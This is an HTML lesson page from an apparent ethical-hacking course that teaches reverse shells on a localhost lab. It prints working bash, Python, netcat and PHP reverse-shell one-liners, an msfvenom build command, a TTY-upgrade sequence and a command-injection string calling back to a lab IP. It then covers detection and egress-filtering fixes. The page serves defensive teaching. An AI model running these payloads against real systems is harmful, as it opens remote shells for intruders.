@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Reverse Shell Payloads · Ethical Edge</title>
+<meta name="description" content="The actual reverse-shell one-liners attackers paste in — bash, python, nc — run against your own lab listener, decoded character by character, then detected and shut down.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@500;600;700&family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="assets/report.css">
+</head>
+<body data-lesson="P.1">
+<nav>
+  <div class="nav-in">
+    <a href="index.html" class="brand"><span class="mark">#</span>Ethical&nbsp;Edge</a>
+    <div class="nav-links">
+      <a href="index.html">← Course</a>
+      <a href="practice.html">The Range</a>
+      <a href="labs.html">Code Labs</a>
+      <button class="theme-btn" id="themeBtn" aria-label="Toggle theme">theme</button>
+    </div>
+  </div>
+</nav>
+
+<header class="hero">
+  <div class="wrap">
+    <div class="eyebrow">// Payload Playbook · P.1 · the actual strings</div>
+    <h1>Reverse shells: the one-liner that calls home</h1>
+    <p class="standfirst">Once an attacker gets to run <em>one</em> command on a box, the first thing they usually run is a reverse shell — a short, ugly string that turns a target into a machine they can type into. Here's exactly what those strings are, what every piece of them does, how to catch one on your own lab, and how a defender spots it.</p>
+    <div class="meta"><span>⏱ ~30 min</span><span>🧪 Hands-on: catch a shell on localhost</span><span>🛡 Detection + fix</span></div>
+  </div>
+</header>
+
+<main>
+<div class="wrap">
+
+<div class="warn"><span>⚖️</span><div><b>Lab only. This is the real thing.</b> These are genuine payloads — the same strings used in real intrusions. Fire them <strong>only</strong> at a machine you own: your own laptop talking to itself, or a lab VM you built. Running a reverse shell against a system you don't have written permission to test is a serious crime (CFAA in the US, Computer Misuse Act in the UK, equivalents elsewhere). Everything below stays on <code>127.0.0.1</code> or your own lab network.</div></div>
+
+<h2>What a reverse shell actually is</h2>
+<p>A normal (<strong>bind</strong>) shell opens a port <em>on the target</em> and waits for you to connect. That almost never works anymore, because firewalls block incoming connections. So attackers flip it around: the target makes an <strong>outbound</strong> connection back to the attacker and pipes its shell through that connection. Outbound is the direction firewalls usually allow (it's how the box reaches the internet), so it sails right out.</p>
+<p>Two halves, always:</p>
+<ul>
+  <li><strong>The listener</strong> — runs on the attacker's machine, waiting for the call. This is the easy half.</li>
+  <li><strong>The payload</strong> — the string that runs on the target and makes the call back. This is the half worth understanding, because the specific string tells you (and a defender) a lot.</li>
+</ul>
+
+<h2>Set up your own lab (Mac)</h2>
+<p>You'll play both roles on one machine. "Attacker" is Terminal window A; "target" is window B. Nothing leaves your laptop.</p>
+<pre>brew install netcat        <span class="c"># gives you a modern nc; macOS ships one too</span></pre>
+<p class="label">Window A — the listener (you, the attacker)</p>
+<pre>nc -lvnp 4444
+<span class="c"># -l listen  -v verbose  -n no DNS  -p port 4444
+# it just sits there: "listening on [any] 4444 ..."</span></pre>
+<p>Leave that running. Now in window B you'll play the target and run a payload. In a real attack this string arrives through something you learned earlier in the course — a command injection bug, a malicious upload, a cracked SSH login. Here, you just paste it yourself.</p>
+
+<h2>Payload 1 — the bash one-liner</h2>
+<p>This is the single most common reverse shell on the internet:</p>
+<pre>bash -i >&amp; /dev/tcp/127.0.0.1/4444 0>&amp;1</pre>
+<p>Run it in window B. Flip back to window A — your listener now shows a prompt. Type <code>whoami</code>, <code>id</code>, <code>ls</code>. You're typing commands that run in window B, from window A. That's a reverse shell. Hit <code>Ctrl-C</code> in A to kill it.</p>
+<p class="label">What every piece does</p>
+<table class="t">
+  <tr><th>Piece</th><th>Meaning</th></tr>
+  <tr><td><code>bash -i</code></td><td>Start an <strong>i</strong>nteractive bash — one that gives a prompt and reads commands.</td></tr>
+  <tr><td><code>/dev/tcp/127.0.0.1/4444</code></td><td>A bash special file. Opening it <em>is</em> making a TCP connection to that IP and port. No separate networking tool needed — bash does it.</td></tr>
+  <tr><td><code>&gt;&amp;</code></td><td>Redirect both stdout <em>and</em> stderr (what the shell prints) into that connection.</td></tr>
+  <tr><td><code>0&gt;&amp;1</code></td><td>Redirect stdin (what the shell reads) from the same place. Now the connection carries input <em>and</em> output.</td></tr>
+</table>
+<p>So the whole line means: "start a shell, and wire its keyboard and screen to a TCP connection back to the attacker." That's the entire trick. Once you can read a payload like this, every variant below is the same idea in a different language.</p>
+
+<h2>Payload 2 — when bash isn't available</h2>
+<p>Minimal containers and some systems don't have a bash with <code>/dev/tcp</code>. Attackers carry a mental list of fallbacks. Same listener in window A, pick whichever language the target has:</p>
+<p class="label">Python</p>
+<pre>python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("127.0.0.1",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'</pre>
+<p>Reads identically: open a socket to the attacker, then <code>dup2</code> points the shell's three standard streams (0/1/2 = stdin/stdout/stderr) at that socket, then launch <code>/bin/sh</code>.</p>
+<p class="label">Netcat with a named pipe (when <code>nc</code> has no <code>-e</code>)</p>
+<pre>rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&amp;1 | nc 127.0.0.1 4444 >/tmp/f</pre>
+<p class="label">PHP (on a web server you've already popped)</p>
+<pre>php -r '$s=fsockopen("127.0.0.1",4444);exec("/bin/sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3");'</pre>
+<div class="callout"><span>🧠</span><div><b>Why so many versions?</b> Attackers don't know in advance what's installed. Part of the skill is fingerprinting the box (<code>which python3 bash nc php</code>) and reaching for a payload the target can actually run. <a href="https://www.revshells.com/" target="_blank" rel="noopener">Reverse-shell generators</a> exist exactly to spit these out for a given IP/port — defenders use the same sites to learn the signatures.</div></div>
+
+<h2>Making the shell usable (TTY upgrade)</h2>
+<p>That first <code>/bin/sh</code> is clumsy: no tab-completion, no arrow keys, <code>Ctrl-C</code> kills your whole session. The next thing attackers do is "upgrade" it to a full terminal. You'll see this exact dance in every writeup:</p>
+<pre>python3 -c 'import pty;pty.spawn("/bin/bash")'   <span class="c"># on the target</span>
+<span class="c"># then: Ctrl-Z to background, and on YOUR side:</span>
+stty raw -echo; fg
+<span class="c"># back on the target:</span>
+export TERM=xterm</pre>
+<p>Now arrows, tab, and <code>Ctrl-C</code> behave. Knowing this exists matters for defenders too: a <code>pty.spawn</code> right after a network connection is a loud signal in process logs.</p>
+
+<h2>Where the raw payload gets turned into a file</h2>
+<p>For persistence or to smuggle past simple filters, attackers wrap the same idea into a binary with <strong>msfvenom</strong> (part of Metasploit). Conceptually:</p>
+<pre>msfvenom -p linux/x64/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 -f elf -o shell.elf</pre>
+<p>That produces a file that, when run on your lab VM, does the exact same call-home as the bash one-liner — just compiled. <strong>We're not going to generate or run a weaponized binary here</strong>; the one-liners already teach the mechanism, and a standalone payload file has no use on a box you already control. The reason to <em>know</em> msfvenom exists is defensive: this is why endpoint protection (EDR) exists, and why the detection below focuses on <em>behaviour</em> (a process making an outbound connection and spawning a shell) rather than on matching a specific string — attackers can always re-encode the string.</p>
+
+<h2>Detect it (the blue-team half)</h2>
+<p>Every reverse shell has the same tell: <strong>a process that shouldn't be talking to the internet suddenly opens an outbound connection and spawns a shell.</strong> On your lab box, with a shell live, look from a third window:</p>
+<pre>lsof -i -nP | grep -E 'bash|python|nc|sh '      <span class="c"># shell holding a network socket = suspicious</span>
+ps -ef | grep -E 'dev/tcp|pty.spawn|-i'          <span class="c"># the payload's fingerprints in the process list</span></pre>
+<p>On a Mac, outbound connections from a shell are exactly what a tool like <strong>LuLu</strong> (free, from the <a href="index.html#level1">Level 1 spyware lesson</a>) pops an alert for. On Linux servers, <strong>auditd</strong> or <strong>osquery</strong> watch for a shell process whose parent is a web server or whose file descriptors point at a socket. In a SIEM the rule is roughly: <em>parent = nginx/php/python → child = /bin/sh with a network connection → alert.</em></p>
+
+<h2>Fix it (why the shell never connects)</h2>
+<ul>
+  <li><strong>Egress filtering.</strong> The payload only works because the box is allowed to make arbitrary outbound connections. Lock outbound traffic to the handful of destinations a server actually needs. A web server that can't open a connection to a random IP can't call home.</li>
+  <li><strong>Don't give the attacker command execution in the first place.</strong> A reverse shell is stage two. Stage one is a bug — command injection, an unsafe upload, a weak SSH password. The whole Level 2 series is about closing stage one.</li>
+  <li><strong>Least privilege.</strong> If the web app runs as a low-privilege user in a container with no shell tools and a read-only filesystem, even a successful payload lands somewhere nearly useless.</li>
+  <li><strong>EDR / behavioural detection</strong> on servers and laptops: alert on "service process spawned an interactive shell," which no re-encoding can hide.</li>
+</ul>
+
+<div class="callout"><span>🧪</span><div><b>Tie it to code:</b> the injection labs are where stage-one command execution actually happens. <a href="labs.html#2.2c-command-injection">Open lab 2.2c (command injection)</a> and notice: the vulnerable version would let you drop in any of the payloads above; the patched version never shells out at all.</div></div>
+
+<h2>Real-world scenario</h2>
+<p>A pentester finds a web app that passes a filename straight to a shell command. They inject <code>; bash -i >&amp; /dev/tcp/10.10.14.3/4444 0>&amp;1</code>, catch the shell on their listener, upgrade the TTY, and now have interactive access as the web user. In the report, that's two findings: the injection (critical) and the fact that the box could reach the internet outbound (the thing that let stage two work). The fix list is exactly the section above. That's the loop this whole course teaches: break it on your own lab, understand every character, then write the fix.</p>
+
+<h2>Quick check</h2>
+<details class="q"><summary>1. Why do attackers prefer a reverse shell over a bind shell?</summary><p>Firewalls almost always block incoming connections to the target but allow outbound ones. A reverse shell has the target connect <em>out</em> to the attacker, riding the direction that's already open.</p></details>
+<details class="q"><summary>2. In <code>bash -i >&amp; /dev/tcp/HOST/PORT 0>&amp;1</code>, what does <code>/dev/tcp/...</code> do?</summary><p>It's a bash special path: opening it makes a TCP connection to that host and port. Bash does the networking itself, so no extra tool is needed. The redirections then wire the shell's input and output through that connection.</p></details>
+<details class="q"><summary>3. A defender can't block the exact payload string, because it can be re-encoded. What should they detect instead?</summary><p>The behaviour: a service process (web server, interpreter) spawning an interactive shell and/or holding an outbound network socket. Behaviour survives re-encoding; a string signature doesn't.</p></details>
+<details class="q"><summary>Challenge</summary><p>Set up egress filtering on your lab VM (e.g. a firewall rule that drops outbound except to your package mirror). Run the bash one-liner again and show that the listener never gets a connection. Explain in one sentence why this defends stage two even if stage one is never fixed.</p></details>
+
+<h2>Sources</h2>
+<ul class="src">
+  <li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md" target="_blank" rel="noopener">PayloadsAllTheThings — Reverse Shell Cheatsheet</a></li>
+  <li><a href="https://gtfobins.github.io/" target="_blank" rel="noopener">GTFOBins — how ordinary binaries get turned into shells</a></li>
+  <li><a href="https://attack.mitre.org/techniques/T1059/" target="_blank" rel="noopener">MITRE ATT&amp;CK T1059 — Command and Scripting Interpreter</a></li>
+</ul>
+
+<div class="backlinks">
+  <a href="index.html#payloads">← Back to the Payload Playbook</a>
+  <a href="payloads-injection.html">Next: injection payloads via curl →</a>
+</div>
+
+</div>
+</main>
+<footer><div>Payload Playbook P.1 · part of the <a href="index.html">Ethical Edge</a> course.</div></footer>
+<script src="assets/theme.js"></script>
+<script src="assets/progress.js"></script>
+</body>
+</html>
